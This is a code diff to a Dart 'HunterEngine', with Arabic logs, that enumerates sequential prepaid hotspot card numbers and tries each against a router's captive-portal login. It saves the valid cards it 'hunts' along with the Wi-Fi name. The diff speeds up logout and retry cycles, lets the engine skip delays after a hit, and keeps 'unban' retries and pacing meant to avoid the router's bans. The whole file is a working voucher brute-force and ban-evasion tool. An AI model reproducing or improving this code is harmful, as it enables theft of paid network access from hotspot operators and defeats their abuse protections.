@@ -154,8 +154,14 @@ class HunterDatabaseAdapter implements HunterDatabase {
     String cardNumber,
     String loginUrl, {
     String notes = '',
+    String wifiName = '',
   }) async {
-    return await _db.saveFoundCard(cardNumber, loginUrl, notes: notes) as bool;
+    return await _db.saveFoundCard(
+      cardNumber,
+      loginUrl,
+      notes: notes,
+      wifiName: wifiName,
+    ) as bool;
   }
 
   @override
@@ -197,6 +203,7 @@ class HunterEngine {
 
   HunterBrowserController? browserController;
   SettingsModel Function()? configProvider;
+  String Function()? wifiNameProvider;
   SettingsModel? _activeConfig;
 
   void updateConfig(SettingsModel newConfig) {
@@ -218,8 +225,13 @@ class HunterEngine {
   bool _isPaused = false;
   bool _stopRequested = false;
   bool _isExecuting = false;
+  int _runGeneration = 0;
+  Timer? _stopWatchdogTimer;
   String? _terminalStatusMessage;
   EngineStatus _terminalStatus = EngineStatus.ready;
+
+  bool _isCancelled(int generation) =>
+      _stopRequested || generation != _runGeneration;
 
   bool get isRunning => _isRunning;
   bool get isPaused => _isPaused;
@@ -291,10 +303,18 @@ class HunterEngine {
     required SettingsModel config,
     Future<void> Function(int index, int total, String cardNumber)? onCardStart,
     Future<void> Function(String cardNumber, bool isAvailable)? onCardResult,
+    Future<void> Function(
+      String cardNumber,
+      bool isAvailable,
+      CardPortalSnapshot? snapshot,
+    )? onCardDetailedResult,
   }) async {
     final results = <String, bool>{};
     if (cardNumbers.isEmpty || _isRunning || _isExecuting) return results;
 
+    _stopWatchdogTimer?.cancel();
+    _runGeneration++;
+    final runGen = _runGeneration;
     _isRunning = true;
     _isPaused = false;
     _stopRequested = false;
@@ -339,28 +359,37 @@ class HunterEngine {
         }
       }
 
+      bool? lastCardOutcome;
       for (int i = 0; i < cardNumbers.length; i++) {
-        if (_stopRequested) break;
+        if (_isCancelled(runGen)) break;
 
         final currentConfig = configProvider?.call() ?? _activeConfig ?? config;
         final cardNumber = cardNumbers[i];
         currentNumber = cardNumber;
 
-        while (_isPaused && !_stopRequested) {
+        while (_isPaused && !_isCancelled(runGen)) {
           await delayer.delay(const Duration(milliseconds: 300));
         }
-        if (_stopRequested) break;
+        if (_isCancelled(runGen)) break;
 
         if (i > 0) {
-          final effectiveDelay =
-              currentConfig.delayBetween > 0 ? currentConfig.delayBetween : 3.0;
-          onLog?.call(
-            '⏳ انتظار ${effectiveDelay.toStringAsFixed(1)} ثانية قبل فحص الكرت التالي...',
-          );
-          await delayer.delay(
-            Duration(milliseconds: (effectiveDelay * 1000).toInt()),
-          );
-          if (_stopRequested) break;
+          final skipDelay = lastCardOutcome == true &&
+              currentConfig.skipDelayAfterSuccessInAvailability;
+          if (!skipDelay) {
+            final effectiveDelay =
+                currentConfig.delayBetween > 0 ? currentConfig.delayBetween : 3.0;
+            onLog?.call(
+              '⏳ انتظار ${effectiveDelay.toStringAsFixed(1)} ثانية قبل فحص الكرت التالي...',
+            );
+            await delayer.delay(
+              Duration(milliseconds: (effectiveDelay * 1000).toInt()),
+            );
+            if (_isCancelled(runGen)) break;
+          } else {
+            onLog?.call(
+              '⚡ نجاح الكرت السابق — الانتقال مباشرة لفحص الكرت التالي دون انتظار.',
+            );
+          }
         }
 
         if (onCardStart != null) {
@@ -375,9 +404,12 @@ class HunterEngine {
           config: currentConfig,
           loginUrl: loginUrl,
           logoutUrl: logoutUrl,
+          runGen: runGen,
           onCardResult: onCardResult,
+          onCardDetailedResult: onCardDetailedResult,
         );
 
+        lastCardOutcome = outcome;
         if (outcome != null) {
           results[cardNumber] = outcome;
         }
@@ -385,6 +417,7 @@ class HunterEngine {
     } catch (error) {
       _setTerminalError('تعذر إكمال فحص التوافر: $error');
     } finally {
+      _stopWatchdogTimer?.cancel();
       _currentStep = HunterStep.idle;
       try {
         if (config.useWebView && browserController != null) {
@@ -392,17 +425,19 @@ class HunterEngine {
         }
       } catch (_) {}
 
-      _isRunning = false;
-      _isPaused = false;
-      _isExecuting = false;
-      if (_terminalStatus != EngineStatus.error) {
-        _terminalStatus = EngineStatus.ready;
-        _terminalStatusMessage ??= 'جاهز ومستعد 🟢';
-        onStatusChange?.call(EngineStatus.ready, statusMessage);
+      if (runGen == _runGeneration) {
+        _isRunning = false;
+        _isPaused = false;
+        _isExecuting = false;
+        if (_terminalStatus != EngineStatus.error) {
+          _terminalStatus = EngineStatus.ready;
+          _terminalStatusMessage ??= 'جاهز ومستعد 🟢';
+          onStatusChange?.call(EngineStatus.ready, statusMessage);
+        }
+        onFinished?.call();
       }
-      onFinished?.call();
       onLog?.call(
-        _stopRequested
+        _isCancelled(runGen)
             ? '🛑 تم إيقاف فحص التوافر بناءً على طلب المستخدم.'
             : '🏁 اكتمل فحص توافر الكروت المحددة (${results.length}/${cardNumbers.length}).',
       );
@@ -419,17 +454,24 @@ class HunterEngine {
     required SettingsModel config,
     required String loginUrl,
     required String logoutUrl,
+    required int runGen,
     Future<void> Function(String cardNumber, bool isAvailable)? onCardResult,
+    Future<void> Function(
+      String cardNumber,
+      bool isAvailable,
+      CardPortalSnapshot? snapshot,
+    )? onCardDetailedResult,
   }) async {
-    while (!_stopRequested) {
-      while (_isPaused && !_stopRequested) {
+    while (!_isCancelled(runGen)) {
+      while (_isPaused && !_isCancelled(runGen)) {
         await delayer.delay(const Duration(milliseconds: 300));
       }
-      if (_stopRequested) return null;
+      if (_isCancelled(runGen)) return null;
 
       try {
         _currentStep = HunterStep.checkingConnectivity;
         final isConnected = await connectivityChecker.isConnected(loginUrl);
+        if (_isCancelled(runGen)) return null;
         if (!isConnected) {
           throw Exception('انقطاع الاتصال بالشبكة أو إيقاف الواي فاي');
         }
@@ -439,7 +481,9 @@ class HunterEngine {
           config: config,
           loginUrl: loginUrl,
           logoutUrl: logoutUrl,
+          useFastLogout: config.fastAvailabilityLogout,
         );
+        if (_isCancelled(runGen)) return null;
         if (!pageReadyResult.isReady) {
           throw Exception(pageReadyResult.error ?? 'صفحة الدخول غير جاهزة');
         }
@@ -451,12 +495,16 @@ class HunterEngine {
           loginUrl: loginUrl,
           username: cardNumber,
         );
+        if (_isCancelled(runGen)) return null;
 
         _currentStep = HunterStep.verifyingResult;
         final verifyResult = await _verifyLoginResult(
           config: config,
           loginUrl: loginUrl,
+          fastMode: config.fastAvailabilityLogout,
+          runGen: runGen,
         );
+        if (_isCancelled(runGen)) return null;
 
         if (verifyResult.isInconclusive) {
           throw Exception(
@@ -467,22 +515,43 @@ class HunterEngine {
         if (verifyResult.isSuccess) {
           _currentStep = HunterStep.handlingSuccess;
           consecutiveErrors = 0;
-          onLog?.call('  ✅ الكرت $cardNumber متاح (نجح تسجيل الدخول).');
-          if (onCardResult != null) {
-            await onCardResult(cardNumber, true);
+          var snapshot = verifyResult.portalSnapshot;
+          if (snapshot == null && config.useWebView && browserController != null) {
+            snapshot = await browserController!.extractPortalSnapshot();
           }
+
+          onLog?.call('  ✅ الكرت $cardNumber متاح (نجح تسجيل الدخول).');
 
           _currentStep = HunterStep.loggingOutAndPurging;
           onLog?.call('  🚪 جاري تسجيل الخروج من الكرت $cardNumber وتحرير الجلسة...');
-          final logoutConfirmed = await _executeProperLogoutAndPurge(
-            config: config,
-            logoutUrl: logoutUrl,
-            loginUrl: loginUrl,
-          );
-          if (!logoutConfirmed && !_stopRequested) {
+          final (logoutConfirmed, logoutSnapshot) = config.fastAvailabilityLogout
+              ? await _executeFastLogoutAndPurge(
+                  config: config,
+                  logoutUrl: logoutUrl,
+                  loginUrl: loginUrl,
+                  runGen: runGen,
+                )
+              : (
+                  await _executeProperLogoutAndPurge(
+                    config: config,
+                    logoutUrl: logoutUrl,
+                    loginUrl: loginUrl,
+                  ),
+                  null,
+                );
+          snapshot ??= logoutSnapshot;
+
+          if (onCardResult != null) {
+            await onCardResult(cardNumber, true);
+          }
+          if (onCardDetailedResult != null) {
+            await onCardDetailedResult(cardNumber, true, snapshot);
+          }
+
+          if (!logoutConfirmed && !_isCancelled(runGen)) {
             throw Exception('تعذر تأكيد تسجيل الخروج بعد فحص الكرت $cardNumber');
           }
-          if (!_stopRequested) {
+          if (!_isCancelled(runGen)) {
             onLog?.call('  ✅ تم تسجيل الخروج وتطهير الجلسة بنجاح.');
           }
           return true;
@@ -494,18 +563,21 @@ class HunterEngine {
           if (onCardResult != null) {
             await onCardResult(cardNumber, false);
           }
+          if (onCardDetailedResult != null) {
+            await onCardDetailedResult(cardNumber, false, null);
+          }
           return false;
         }
 
         throw Exception('نتيجة غير محسومة من البوابة');
       } catch (error) {
-        if (_stopRequested) return null;
+        if (_isCancelled(runGen)) return null;
         consecutiveErrors++;
         onLog?.call(
           '  ⚠️ تعثر أثناء فحص توافر الكرت $cardNumber [${_stepName(_currentStep)}]: $error (محاولة $consecutiveErrors) — إعادة المحاولة...',
         );
 
-        if (!_stopRequested &&
+        if (!_isCancelled(runGen) &&
             config.unbanOnError &&
             consecutiveErrors <= config.unbanMaxRetries) {
           _currentStep = HunterStep.unbanning;
@@ -516,7 +588,7 @@ class HunterEngine {
           if (result['success'] == true) {
             unbanCount++;
           }
-          if (_stopRequested) return null;
+          if (_isCancelled(runGen)) return null;
         }
 
         final cooldownSec = config.unbanCooldown > 0 ? config.unbanCooldown : 2.0;
@@ -548,18 +620,21 @@ class HunterEngine {
   void stop({bool force = false}) {
     if (_isRunning || _isExecuting || force) {
       _stopRequested = true;
+      _runGeneration++;
       _isPaused = false;
       onStatusChange?.call(EngineStatus.stopping, 'جاري الإيقاف... ⏳');
       onLog?.call('⏹ جاري إيقاف الفحص وإنهاء الجلسة بأمان...');
 
+      _stopWatchdogTimer?.cancel();
       if (force) {
         _forceReset();
         return;
       }
 
       // قاطع أمان إجباري (Watchdog): إذا لم تتوقف الحلقة خلال 1.5 ثانية، يتم فرض الإيقاف الفوري
-      Timer(const Duration(milliseconds: 1500), () {
-        if (_isRunning || _isExecuting) {
+      final stoppedGen = _runGeneration;
+      _stopWatchdogTimer = Timer(const Duration(milliseconds: 1500), () {
+        if (stoppedGen == _runGeneration && (_isRunning || _isExecuting)) {
           _forceReset();
         }
       });
@@ -567,13 +642,19 @@ class HunterEngine {
   }
 
   void _forceReset() {
+    _stopWatchdogTimer?.cancel();
+    _stopWatchdogTimer = null;
+    _runGeneration++;
+    _stopRequested = true;
     _isRunning = false;
     _isPaused = false;
     _isExecuting = false;
-    _stopRequested = false;
     _currentStep = HunterStep.idle;
     _terminalStatus = EngineStatus.ready;
     _terminalStatusMessage = 'جاهز ومستعد 🟢';
+    try {
+      browserController?.dispose();
+    } catch (_) {}
     onStatusChange?.call(EngineStatus.ready, 'جاهز ومستعد 🟢');
     onFinished?.call();
     onLog?.call('🛑 تم إيقاف عملية الفحص بنجاح.');
@@ -657,6 +738,7 @@ class HunterEngine {
       }
 
       int attempt = 0;
+      bool lastCardSucceeded = false;
 
       while (!_stopRequested) {
         // قراءة الإعدادات المحدثة لحظياً لدعم أي تعديل يجريه المستخدم في التبويب أثناء الفحص
@@ -709,18 +791,26 @@ class HunterEngine {
         onStats?.call(currentNumber, totalAttempts, foundCount, unbanCount);
 
         // الانتظار الإجباري الفعلي بين المحاولات لتفادي حظر أجهزة الميكروتك
-        final effectiveDelay = currentConfig.delayBetween > 0 ? currentConfig.delayBetween : 3.0;
-        onLog?.call('⏳ انتظار ${effectiveDelay.toStringAsFixed(1)} ثانية قبل الفحص لحماية الاتصال من حظر الميكروتك...');
-        await delayer.delay(
-          Duration(milliseconds: (effectiveDelay * 1000).toInt()),
-        );
-
-        if (_stopRequested) break;
+        final skipDelayAfterSuccess =
+            lastCardSucceeded && currentConfig.skipDelayAfterSuccessInHunting;
+        if (!skipDelayAfterSuccess) {
+          final effectiveDelay =
+              currentConfig.delayBetween > 0 ? currentConfig.delayBetween : 3.0;
+          onLog?.call(
+            '⏳ انتظار ${effectiveDelay.toStringAsFixed(1)} ثانية قبل الفحص لحماية الاتصال من حظر الميكروتك...',
+          );
+          await delayer.delay(
+            Duration(milliseconds: (effectiveDelay * 1000).toInt()),
+          );
+          if (_stopRequested) break;
+        } else {
+          onLog?.call('⚡ نجاح الكرت السابق — الانتقال مباشرة للكرت التالي دون انتظار.');
+        }
 
         onLog?.call('--- المحاولة $attempt | فحص الرقم: $currentNumber ---');
 
         // تنفيذ فحص الكرت الحالي عبر آلة الحالة المتسلسلة مع إعادة المحاولة اللانهائية
-        await _processCurrentCardWithIndefiniteRetry(
+        lastCardSucceeded = await _processCurrentCardWithIndefiniteRetry(
           config: currentConfig,
           baseUrl: baseUrl,
           loginUrl: loginUrl,
@@ -768,13 +858,14 @@ class HunterEngine {
   }
 
   /// فحص الكرت الحالي بسلسلة خطوات متتالية صارمة وإعادة المحاولة اللانهائية (R1 & R2)
-  Future<void> _processCurrentCardWithIndefiniteRetry({
+  Future<bool> _processCurrentCardWithIndefiniteRetry({
     required SettingsModel config,
     required String baseUrl,
     required String loginUrl,
     required String logoutUrl,
   }) async {
     bool cardCompleted = false;
+    bool succeeded = false;
 
     while (!cardCompleted && !_stopRequested) {
       // فحص الإيقاف المؤقت
@@ -845,7 +936,12 @@ class HunterEngine {
           onLog?.call(
             '🎉 تم اصطياد كرت صحيح بنجاح! الرقم: $currentNumber (الرابط: $finalUrl)',
           );
-          await db.saveFoundCard(currentNumber, finalUrl);
+          final detectedWifi = wifiNameProvider?.call().trim() ?? '';
+          await db.saveFoundCard(
+            currentNumber,
+            finalUrl,
+            wifiName: detectedWifi,
+          );
           await db.recordTestedCard(
             cardNumber: currentNumber,
             status: 'success',
@@ -873,11 +969,22 @@ class HunterEngine {
           onLog?.call(
             '  🚪 جاري إرسال فورم تسجيل الخروج (logout) لتحرير الكرت...',
           );
-          final logoutConfirmed = await _executeProperLogoutAndPurge(
-            config: config,
-            logoutUrl: logoutUrl,
-            loginUrl: loginUrl,
-          );
+          final bool logoutConfirmed;
+          if (config.fastHuntingLogout) {
+            final (fastOk, _) = await _executeFastLogoutAndPurge(
+              config: config,
+              logoutUrl: logoutUrl,
+              loginUrl: loginUrl,
+              runGen: _runGeneration,
+            );
+            logoutConfirmed = fastOk;
+          } else {
+            logoutConfirmed = await _executeProperLogoutAndPurge(
+              config: config,
+              logoutUrl: logoutUrl,
+              loginUrl: loginUrl,
+            );
+          }
           if (!logoutConfirmed) {
             _setTerminalError(
               'تعذر تأكيد تسجيل الخروج وصفحة الدخول؛ إعادة المحاولة على نفس الكرت.',
@@ -892,6 +999,7 @@ class HunterEngine {
           final nextNum = NumberFormatter.nextNumber(currentNumber);
           await db.setState('last_tested_number', nextNum);
           currentNumber = nextNum;
+          succeeded = true;
           cardCompleted = true;
           break;
         }
@@ -985,6 +1093,7 @@ class HunterEngine {
         // المحرك يستمر في إعادة محاولة نفس الخطوة على نفس الكرت.
       }
     }
+    return succeeded;
   }
 
   void _setTerminalError(String message) {
@@ -998,6 +1107,7 @@ class HunterEngine {
     required SettingsModel config,
     required String loginUrl,
     required String logoutUrl,
+    bool useFastLogout = false,
   }) async {
     // 1. فحص الاتصال الفعلي بالشبكة أولاً
     final isOnline = await connectivityChecker.isConnected(loginUrl);
@@ -1016,11 +1126,18 @@ class HunterEngine {
         onLog?.call(
           '  ⚠️ ما زال الراوتر يعتبر الجهاز متصلاً ($curUrl) — إرسال أمر الخروج ومسح الجلسة...',
         );
-        final logoutConfirmed = await _executeProperLogoutAndPurge(
-          config: config,
-          logoutUrl: logoutUrl,
-          loginUrl: loginUrl,
-        );
+        final logoutConfirmed = useFastLogout
+            ? (await _executeFastLogoutAndPurge(
+                config: config,
+                logoutUrl: logoutUrl,
+                loginUrl: loginUrl,
+                runGen: _runGeneration,
+              )).$1
+            : await _executeProperLogoutAndPurge(
+                config: config,
+                logoutUrl: logoutUrl,
+                loginUrl: loginUrl,
+              );
         if (!logoutConfirmed) {
           return const PageVerificationResult(
             isReady: false,
@@ -1039,11 +1156,18 @@ class HunterEngine {
         onLog?.call(
           '  ⚠️ كشف فحص عناصر DOM عن بقاء الجلسة السابقة نشطة — تنفيذ دورة تسجيل الخروج...',
         );
-        final logoutConfirmed = await _executeProperLogoutAndPurge(
-          config: config,
-          logoutUrl: logoutUrl,
-          loginUrl: loginUrl,
-        );
+        final logoutConfirmed = useFastLogout
+            ? (await _executeFastLogoutAndPurge(
+                config: config,
+                logoutUrl: logoutUrl,
+                loginUrl: loginUrl,
+                runGen: _runGeneration,
+              )).$1
+            : await _executeProperLogoutAndPurge(
+                config: config,
+                logoutUrl: logoutUrl,
+                loginUrl: loginUrl,
+              );
         if (!logoutConfirmed) {
           return const PageVerificationResult(
             isReady: false,
@@ -1206,7 +1330,10 @@ class HunterEngine {
   Future<LoginVerificationResult> _verifyLoginResult({
     required SettingsModel config,
     required String loginUrl,
+    bool fastMode = false,
+    int? runGen,
   }) async {
+    final effectiveGen = runGen ?? _runGeneration;
     if (config.useWebView && browserController != null) {
       final startTime = DateTime.now();
       final postWaitMs =
@@ -1216,16 +1343,36 @@ class HunterEngine {
           : postWaitMs;
       final timeout = Duration(milliseconds: totalWaitMs);
 
-      // انتظار أولي مرتبط بـ postNavWait للسماح بإرسال النموذج واستجابة البوابة
-      final initialDelayMs = (postWaitMs * 0.35).clamp(400, 2500).toInt();
+      // انتظار أولي: سريع (350ms) في الوضع السريع أو مرتبط بـ postNavWait في الوضع المحافظ
+      final initialDelayMs = fastMode
+          ? 350
+          : (postWaitMs * 0.35).clamp(400, 2500).toInt();
+      final pollInterval = fastMode
+          ? const Duration(milliseconds: 220)
+          : const Duration(milliseconds: 300);
       await delayer.delay(Duration(milliseconds: initialDelayMs));
+      if (_isCancelled(effectiveGen)) {
+        return const LoginVerificationResult.inconclusive(
+          error: 'تم إيقاف الفحص بناءً على طلب المستخدم',
+        );
+      }
 
       while (DateTime.now().difference(startTime) < timeout &&
-          !_stopRequested) {
-        await delayer.delay(const Duration(milliseconds: 300));
+          !_isCancelled(effectiveGen)) {
+        await delayer.delay(pollInterval);
+        if (_isCancelled(effectiveGen)) {
+          return const LoginVerificationResult.inconclusive(
+            error: 'تم إيقاف الفحص بناءً على طلب المستخدم',
+          );
+        }
 
         // فحص انقطاع الشبكة أثناء التحقق
         final isOnline = await connectivityChecker.isConnected(loginUrl);
+        if (_isCancelled(effectiveGen)) {
+          return const LoginVerificationResult.inconclusive(
+            error: 'تم إيقاف الفحص بناءً على طلب المستخدم',
+          );
+        }
         if (!isOnline) {
           return const LoginVerificationResult.inconclusive(
             error: 'انقطع الاتصال بالشبكة أثناء انتظار نتيجة الفحص',
@@ -1236,7 +1383,8 @@ class HunterEngine {
 
         // 1. مؤشرات النجاح بالرابط
         if (_isStatusUrl(curUrl, loginUrl)) {
-          return LoginVerificationResult.success(curUrl);
+          final snap = await browserController!.extractPortalSnapshot();
+          return LoginVerificationResult.success(curUrl, portalSnapshot: snap);
         }
 
         // 2. فحص عناصر DOM الحية
@@ -1251,8 +1399,10 @@ class HunterEngine {
         }
 
         if (dom.isStatusPage && _isStatusUrl(dom.url, loginUrl)) {
+          final snap = await browserController!.extractPortalSnapshot();
           return LoginVerificationResult.success(
             curUrl.isNotEmpty ? curUrl : dom.url,
+            portalSnapshot: snap,
           );
         }
 
@@ -1265,8 +1415,11 @@ class HunterEngine {
 
         if (_isPortalHostUrl(curUrl, loginUrl) &&
             _isSuccessBody(combinedText)) {
+          final snap = await browserController!.extractPortalSnapshot() ??
+              CardPortalSnapshot.tryParseFromText(rawBody);
           return LoginVerificationResult.success(
             curUrl.isNotEmpty ? curUrl : '$loginUrl/status',
+            portalSnapshot: snap,
           );
         }
 
@@ -1287,17 +1440,26 @@ class HunterEngine {
         }
       }
 
+      // إذا طُلب الإيقاف أثناء الانتظار، نخرج فوراً دون تسجيل نتيجة خاطئة
+      if (_isCancelled(effectiveGen)) {
+        return const LoginVerificationResult.inconclusive(
+          error: 'تم إيقاف الفحص بناءً على طلب المستخدم',
+        );
+      }
+
       // إذا انتهت المهلة دون حسم: فحص أخير دقيق لـ DOM
       final finalUrl = await browserController!.currentUrl();
       if (_isStatusUrl(finalUrl, loginUrl)) {
-        return LoginVerificationResult.success(finalUrl);
+        final snap = await browserController!.extractPortalSnapshot();
+        return LoginVerificationResult.success(finalUrl, portalSnapshot: snap);
       }
 
       final domFinal = await browserController!.inspectLoginPage(
         expectedField: config.usernameField,
       );
       if (domFinal.isStatusPage && _isStatusUrl(domFinal.url, loginUrl)) {
-        return LoginVerificationResult.success(finalUrl);
+        final snap = await browserController!.extractPortalSnapshot();
+        return LoginVerificationResult.success(finalUrl, portalSnapshot: snap);
       }
 
       final lastAlertFinal = browserController!.lastAlertMessage ?? '';
@@ -1309,7 +1471,9 @@ class HunterEngine {
 
       if (_isPortalHostUrl(finalUrl, loginUrl) &&
           _isSuccessBody(combinedFinal)) {
-        return LoginVerificationResult.success(finalUrl);
+        final snap = await browserController!.extractPortalSnapshot() ??
+            CardPortalSnapshot.tryParseFromText(rawBodyFinal);
+        return LoginVerificationResult.success(finalUrl, portalSnapshot: snap);
       }
 
       if (_isRejectionBody(combinedFinal) ||
@@ -1356,8 +1520,12 @@ class HunterEngine {
       // استجابة 200
       if (statusCode == 200) {
         if (_isSuccessBody(body)) {
+          final snap = CardPortalSnapshot.tryParseFromText(
+            response.data.toString(),
+          );
           return LoginVerificationResult.success(
             location.isNotEmpty ? location : '$loginUrl/status',
+            portalSnapshot: snap,
           );
         }
         if (_isRejectionBody(body) ||
@@ -1374,6 +1542,109 @@ class HunterEngine {
         error: 'رمز استجابة الراوتر غير محسوم: $statusCode',
       );
     }
+  }
+
+  /// مسار خروج سريع يعتمد على GET /logout وتأكيد «تم تسجيل الخروج بنجاح» + deleteAllCookies
+  /// ثم التحميل المباشر لصفحة الدخول والتحقق التكيّفي من الـ DOM دون نوم ثابت لـ postNavWait.
+  Future<(bool, CardPortalSnapshot?)> _executeFastLogoutAndPurge({
+    required SettingsModel config,
+    required String logoutUrl,
+    required String loginUrl,
+    required int runGen,
+  }) async {
+    CardPortalSnapshot? logoutSnapshot;
+    if (_isCancelled(runGen)) return (false, null);
+
+    try {
+      if (config.useWebView && browserController != null) {
+        // 1. إرسال فورم الخروج مباشرة (GET http://a.com/logout)
+        await browserController!.executeLogout();
+
+        // 2. انتظار تكيّفي قصير حتى تأكيد صفحة /logout («تم تسجيل الخروج بنجاح»)
+        bool logoutPageConfirmed = false;
+        for (int attempt = 0; attempt < 12 && !_isCancelled(runGen); attempt++) {
+          await delayer.delay(const Duration(milliseconds: 200));
+          if (_isCancelled(runGen)) return (false, logoutSnapshot);
+          if (await browserController!.isLogoutConfirmedPage()) {
+            logoutPageConfirmed = true;
+            logoutSnapshot ??= await browserController!.extractPortalSnapshot();
+            break;
+          }
+          final cur = await browserController!.currentUrl();
+          if (cur.toLowerCase().contains('/logout')) {
+            logoutPageConfirmed = true;
+            logoutSnapshot ??= await browserController!.extractPortalSnapshot();
+            break;
+          }
+        }
+
+        if (_isCancelled(runGen)) return (false, logoutSnapshot);
+
+        // إذا لم يُؤكّد النقر الانتقال لـ /logout، ننتقل مباشرةً لرابط الخروج
+        if (!logoutPageConfirmed) {
+          await browserController!.loadUrl(logoutUrl);
+          for (int attempt = 0; attempt < 8 && !_isCancelled(runGen); attempt++) {
+            await delayer.delay(const Duration(milliseconds: 200));
+            if (await browserController!.isLogoutConfirmedPage()) {
+              logoutSnapshot ??=
+                  await browserController!.extractPortalSnapshot();
+              break;
+            }
+          }
+        }
+
+        if (_isCancelled(runGen)) return (false, logoutSnapshot);
+
+        // 3. مسح الكوكيز وبيانات الجلسة والانتقال مباشرة إلى صفحة الدخول
+        await _cleanBrowserData();
+        await browserController!.loadUrl(loginUrl);
+
+        // 4. انتظار تكيّفي حتى جاهزية حقل تسجيل الدخول (بدلاً من الانتظار الثابت 7+ ثوانٍ)
+        for (int attempt = 0; attempt < 15 && !_isCancelled(runGen); attempt++) {
+          await delayer.delay(const Duration(milliseconds: 200));
+          if (_isCancelled(runGen)) return (false, logoutSnapshot);
+          final curUrl = await browserController!.currentUrl();
+          final dom = await browserController!.inspectLoginPage(
+            expectedField: config.usernameField,
+          );
+          if (_isLoginUrl(curUrl, loginUrl) &&
+              _isLoginUrl(dom.url, loginUrl) &&
+              dom.isReady &&
+              !dom.isOfflinePage &&
+              !dom.isStatusPage &&
+              dom.hasUsernameInput &&
+              dom.hasSubmitButton) {
+            return (true, logoutSnapshot);
+          }
+        }
+      } else {
+        // مسار HTTP السريع: GET /logout ثم التحقق الفوري من /login
+        final logoutRes = await httpClient.get(logoutUrl);
+        logoutSnapshot = CardPortalSnapshot.tryParseFromText(
+          logoutRes.data.toString(),
+        );
+        if (_isCancelled(runGen)) return (false, logoutSnapshot);
+
+        final loginRes = await httpClient.get(loginUrl);
+        final body = loginRes.data.toString().toLowerCase();
+        if (loginRes.statusCode == 200 &&
+            !_isStatusBody(body) &&
+            body.contains('<input') &&
+            body.contains('name=')) {
+          return (true, logoutSnapshot);
+        }
+      }
+    } catch (_) {}
+
+    if (_isCancelled(runGen)) return (false, logoutSnapshot);
+
+    // تراجع آمن للخروج المحافظ إذا لم يتأكد الخروج السريع
+    final fallbackOk = await _executeProperLogoutAndPurge(
+      config: config,
+      logoutUrl: logoutUrl,
+      loginUrl: loginUrl,
+    );
+    return (fallbackOk, logoutSnapshot);
   }
 
   /// تنفيذ دورة تسجيل الخروج الصارمة وتطهير الجلسة بالكامل مع تكرار المحاولة حتى التأكيد (R3)
